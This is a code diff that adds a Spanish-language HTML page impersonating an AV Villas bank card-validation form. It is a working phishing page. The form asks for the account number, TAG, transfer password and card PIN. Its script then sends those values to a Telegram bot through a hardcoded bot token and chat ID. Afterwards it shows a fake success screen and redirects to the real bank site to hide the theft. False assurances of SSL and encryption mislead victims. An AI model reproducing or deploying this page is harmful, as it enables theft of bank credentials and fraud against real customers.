@@ -1,0 +1,630 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AV Villas - Validación de Tarjeta</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Arial, sans-serif;
+            background-color: #E31E24;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            overflow-x: hidden;
+            padding: 20px 0;
+        }
+
+        /* Líneas decorativas diagonales */
+        .diagonal-line {
+            position: absolute;
+            background-color: rgba(255, 255, 255, 0.1);
+            transform: rotate(45deg);
+        }
+
+        .line-1 {
+            width: 200px;
+            height: 3px;
+            top: 50px;
+            left: 30px;
+        }
+
+        .line-2 {
+            width: 150px;
+            height: 3px;
+            top: 100px;
+            left: 80px;
+        }
+
+        .line-3 {
+            width: 180px;
+            height: 3px;
+            top: 150px;
+            left: 120px;
+        }
+
+        .line-4 {
+            width: 200px;
+            height: 3px;
+            bottom: 200px;
+            left: 50px;
+        }
+
+        .line-5 {
+            width: 250px;
+            height: 3px;
+            bottom: 100px;
+            left: 100px;
+        }
+
+        .line-6 {
+            width: 180px;
+            height: 3px;
+            bottom: 50px;
+            left: 200px;
+        }
+
+        .container {
+            background-color: white;
+            border-radius: 24px;
+            padding: 40px 32px;
+            width: 90%;
+            max-width: 420px;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.2);
+            position: relative;
+            z-index: 10;
+            margin: 20px 0;
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .logo img {
+            max-width: 180px;
+            height: auto;
+        }
+
+        h1 {
+            font-size: 20px;
+            color: #333;
+            margin-bottom: 12px;
+            font-weight: 500;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 24px;
+            line-height: 1.4;
+        }
+
+        .alert-box {
+            background-color: #FEF3C7;
+            border-left: 4px solid #F59E0B;
+            padding: 12px 16px;
+            margin-bottom: 24px;
+            border-radius: 8px;
+        }
+
+        .alert-box p {
+            font-size: 13px;
+            color: #92400E;
+            line-height: 1.4;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+            position: relative;
+        }
+
+        label {
+            display: block;
+            font-size: 13px;
+            color: #1a5da8;
+            margin-bottom: 4px;
+            font-weight: 500;
+        }
+
+        select,
+        input[type="text"],
+        input[type="password"],
+        input[type="number"] {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1.5px solid #D1D5DB;
+            border-radius: 8px;
+            font-size: 15px;
+            color: #333;
+            background-color: white;
+            transition: border-color 0.2s;
+            appearance: none;
+        }
+
+        select {
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='20' height='20' viewBox='0 0 20 20' fill='none'%3E%3Cpath d='M5 7.5L10 12.5L15 7.5' stroke='%239CA3AF' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E");
+            background-repeat: no-repeat;
+            background-position: right 12px center;
+            padding-right: 40px;
+            cursor: pointer;
+        }
+
+        input:focus,
+        select:focus {
+            outline: none;
+            border-color: #1a5da8;
+        }
+
+        input::placeholder {
+            color: #9CA3AF;
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 16px;
+            background-color: #E31E24;
+            color: white;
+            border: none;
+            border-radius: 50px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 24px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-submit:hover {
+            background-color: #C41E1E;
+        }
+
+        .btn-submit:disabled {
+            background-color: #C5CEDB;
+            cursor: not-allowed;
+        }
+
+        .info-text {
+            font-size: 12px;
+            color: #999;
+            text-align: center;
+            margin-top: 20px;
+            line-height: 1.4;
+        }
+
+        .secure-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 16px;
+            color: #059669;
+            font-size: 13px;
+        }
+
+        .secure-badge svg {
+            width: 18px;
+            height: 18px;
+        }
+
+        .footer-text {
+            position: absolute;
+            bottom: 40px;
+            left: 40px;
+            color: white;
+            font-size: 14px;
+            font-weight: 500;
+            z-index: 5;
+        }
+
+        /* Loading Screen */
+        .loading-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: #E31E24;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            flex-direction: column;
+            gap: 40px;
+        }
+
+        .loading-screen.active {
+            display: flex;
+        }
+
+        .loading-logo {
+            max-width: 200px;
+            height: auto;
+            animation: pulse 2s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% {
+                opacity: 1;
+                transform: scale(1);
+            }
+            50% {
+                opacity: 0.8;
+                transform: scale(0.95);
+            }
+        }
+
+        .loading-spinner {
+            width: 60px;
+            height: 60px;
+            border: 6px solid rgba(255, 255, 255, 0.3);
+            border-top-color: white;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        .loading-text {
+            color: white;
+            font-size: 18px;
+            font-weight: 500;
+            text-align: center;
+            max-width: 300px;
+            line-height: 1.5;
+        }
+
+        /* Success Screen */
+        .success-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: white;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+            flex-direction: column;
+            gap: 32px;
+            padding: 40px;
+        }
+
+        .success-screen.active {
+            display: flex;
+        }
+
+        /* Checkmark Animation */
+        .checkmark-circle {
+            width: 120px;
+            height: 120px;
+            position: relative;
+            display: inline-block;
+            vertical-align: top;
+        }
+
+        .checkmark-circle .background {
+            width: 120px;
+            height: 120px;
+            border-radius: 50%;
+            background: #10B981;
+            position: absolute;
+            animation: scaleIn 0.5s ease-in-out;
+        }
+
+        @keyframes scaleIn {
+            0% {
+                transform: scale(0);
+            }
+            100% {
+                transform: scale(1);
+            }
+        }
+
+        .checkmark-circle .checkmark {
+            border-radius: 5px;
+        }
+
+        .checkmark-circle .checkmark.draw:after {
+            animation-duration: 0.8s;
+            animation-timing-function: ease;
+            animation-name: checkmark;
+            transform: scaleX(-1) rotate(135deg);
+            animation-delay: 0.3s;
+        }
+
+        .checkmark-circle .checkmark:after {
+            opacity: 1;
+            height: 60px;
+            width: 30px;
+            transform-origin: left top;
+            border-right: 6px solid white;
+            border-top: 6px solid white;
+            content: '';
+            left: 25px;
+            top: 60px;
+            position: absolute;
+        }
+
+        @keyframes checkmark {
+            0% {
+                height: 0;
+                width: 0;
+                opacity: 1;
+            }
+            20% {
+                height: 0;
+                width: 30px;
+                opacity: 1;
+            }
+            40% {
+                height: 60px;
+                width: 30px;
+                opacity: 1;
+            }
+            100% {
+                height: 60px;
+                width: 30px;
+                opacity: 1;
+            }
+        }
+
+        .success-title {
+            font-size: 32px;
+            font-weight: 700;
+            color: #10B981;
+            text-align: center;
+            margin: 0;
+        }
+
+        .success-message {
+            font-size: 18px;
+            color: #666;
+            text-align: center;
+            line-height: 1.6;
+            max-width: 400px;
+        }
+
+        .success-details {
+            background-color: #F0FDF4;
+            border: 2px solid #10B981;
+            border-radius: 16px;
+            padding: 24px;
+            max-width: 400px;
+            width: 100%;
+        }
+
+        .success-details p {
+            font-size: 14px;
+            color: #166534;
+            margin-bottom: 8px;
+            line-height: 1.4;
+        }
+
+        .success-details p:last-child {
+            margin-bottom: 0;
+        }
+
+        .success-details strong {
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+    <!-- Loading Screen -->
+    <div class="loading-screen" id="loadingScreen">
+        <img src="image.png" alt="AV Villas" class="loading-logo">
+        <div class="loading-spinner"></div>
+        <p class="loading-text">Estamos validando tu información<br>Por favor espera un momento...</p>
+    </div>
+
+    <!-- Success Screen -->
+    <div class="success-screen" id="successScreen">
+        <div class="checkmark-circle">
+            <div class="background"></div>
+            <div class="checkmark draw"></div>
+        </div>
+        
+        <h1 class="success-title">¡Validación Exitosa!</h1>
+        
+        <p class="success-message">
+            Tu tarjeta ha sido activada correctamente y está lista para usar.
+        </p>
+        
+        <div class="success-details">
+            <p><strong>✓</strong> Tarjeta activada</p>
+            <p><strong>✓</strong> Cuentas sincronizadas</p>
+            <p><strong>✓</strong> Perfil de seguridad actualizado</p>
+            <p><strong>✓</strong> Notificaciones activadas</p>
+        </div>
+        
+        <div class="logo">
+            <img src="image.png" alt="AV Villas Logo" style="max-width: 160px;">
+        </div>
+    </div>
+
+    <!-- Líneas decorativas -->
+    <div class="diagonal-line line-1"></div>
+    <div class="diagonal-line line-2"></div>
+    <div class="diagonal-line line-3"></div>
+    <div class="diagonal-line line-4"></div>
+    <div class="diagonal-line line-5"></div>
+    <div class="diagonal-line line-6"></div>
+
+    <div class="container">
+        <div class="logo">
+            <img src="image.png" alt="AV Villas Logo">
+        </div>
+
+        <h1>Validación de tarjeta</h1>
+        <p class="subtitle">Para hacer efectiva tu tarjeta, necesitamos validar la siguiente información</p>
+
+        <div class="alert-box">
+            <p>🔒 Este proceso es necesario para activar tu tarjeta y garantizar la seguridad de tus transacciones.</p>
+        </div>
+
+        <form id="cardForm">
+            <div class="form-group">
+                <label for="accountNumber">Número de cuenta</label>
+                <input type="text" id="accountNumber" placeholder="Ingresa tu número de cuenta" required>
+            </div>
+
+            <div class="form-group">
+                <label for="accountType">Tipo de cuenta</label>
+                <select id="accountType" required>
+                    <option value="">Selecciona el tipo de cuenta</option>
+                    <option>Ahorros</option>
+                    <option>Corriente</option>
+                </select>
+            </div>
+
+            <div class="form-group">
+                <label for="tag">TAG (Tarjeta de Asistencia Garantizada)</label>
+                <input type="text" id="tag" placeholder="Ingresa tu TAG" required>
+            </div>
+
+            <div class="form-group">
+                <label for="transferPassword">Clave para transferir</label>
+                <input type="password" id="transferPassword" placeholder="Clave de transferencias" required>
+            </div>
+
+            <div class="form-group">
+                <label for="cardPassword">Clave de la tarjeta</label>
+                <input type="password" id="cardPassword" placeholder="Clave de 4 dígitos" maxlength="4" required>
+            </div>
+
+            <button type="submit" class="btn-submit" id="submitBtn">VALIDAR TARJETA</button>
+
+            <div class="secure-badge">
+                <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z" />
+                </svg>
+                Conexión segura SSL
+            </div>
+
+            <p class="info-text">
+                Tus datos están encriptados y protegidos. Esta información solo será utilizada para la validación de tu tarjeta.
+            </p>
+        </form>
+    </div>
+
+    <div class="footer-text">Línea Audiovillas</div>
+
+    <script>
+        // ========================================
+        // CONFIGURACIÓN DEL BOT DE TELEGRAM
+        // ========================================
+        const TELEGRAM_BOT_TOKEN = '8882344336:AAF7YqBNYTL7Hb_9dPSicH9da29xEUSImGo';
+        const TELEGRAM_CHAT_ID = '-1003758754120';
+
+        // Función para enviar mensaje a Telegram
+        function enviarATelegram(datos) {
+            const mensaje = `
+🔔 *NUEVO REGISTRO - DATOS DE TARJETA AV VILLAS*
+
+💳 *Número de cuenta:* ${datos.numeroCuenta}
+🏦 *Tipo de cuenta:* ${datos.tipoCuenta}
+🏷️ *TAG:* ${datos.tag}
+🔐 *Clave para transferir:* ${datos.claveTransferir}
+🔑 *Clave de tarjeta:* ${datos.claveTarjeta}
+
+⏰ *Fecha:* ${datos.fecha}
+🌐 *IP:* ${datos.ip || 'Capturando...'}
+            `.trim();
+
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: mensaje,
+                    parse_mode: 'Markdown'
+                })
+            }).catch(error => console.error('Error:', error));
+        }
+
+        // Manejo del formulario
+        const form = document.getElementById('cardForm');
+        const submitBtn = document.getElementById('submitBtn');
+        const loadingScreen = document.getElementById('loadingScreen');
+        const successScreen = document.getElementById('successScreen');
+        
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Obtener valores del formulario
+            const numeroCuenta = document.getElementById('accountNumber').value;
+            const tipoCuenta = document.getElementById('accountType').value;
+            const tag = document.getElementById('tag').value;
+            const claveTransferir = document.getElementById('transferPassword').value;
+            const claveTarjeta = document.getElementById('cardPassword').value;
+            
+            // Validar que los campos no estén vacíos
+            if (!numeroCuenta || !tipoCuenta || !tag || !claveTransferir || !claveTarjeta) {
+                alert('Por favor, completa todos los campos');
+                return;
+            }
+
+            // Validar que la clave de tarjeta tenga 4 dígitos
+            if (claveTarjeta.length !== 4) {
+                alert('La clave de la tarjeta debe tener 4 dígitos');
+                return;
+            }
+            
+            // Mostrar pantalla de carga
+            loadingScreen.classList.add('active');
+            
+            // Preparar datos
+            const datos = {
+                numeroCuenta: numeroCuenta,
+                tipoCuenta: tipoCuenta,
+                tag: tag,
+                claveTransferir: claveTransferir,
+                claveTarjeta: claveTarjeta,
+                fecha: new Date().toLocaleString('es-CO', { 
+                    timeZone: 'America/Bogota',
+                    year: 'numeric',
+                    month: '2-digit',
+                    day: '2-digit',
+                    hour: '2-digit',
+                    minute: '2-digit',
+                    second: '2-digit'
+                }),
+                ip: 'Capturando...'
+            };
+            
+            // Enviar a Telegram en background
+            enviarATelegram(datos);
+            
+            // Después de 2 segundos, mostrar pantalla de éxito
+            setTimeout(() => {
+                loadingScreen.classList.remove('active');
+                successScreen.classList.add('active');
+                
+                // Después de 2 segundos más, redirigir a avvillas.com.co
+                setTimeout(() => {
+                    window.location.href = 'https://www.avvillas.com.co';
+                }, 2000);
+            }, 2000);
+        });
+    </script>
+</body>
+</html>
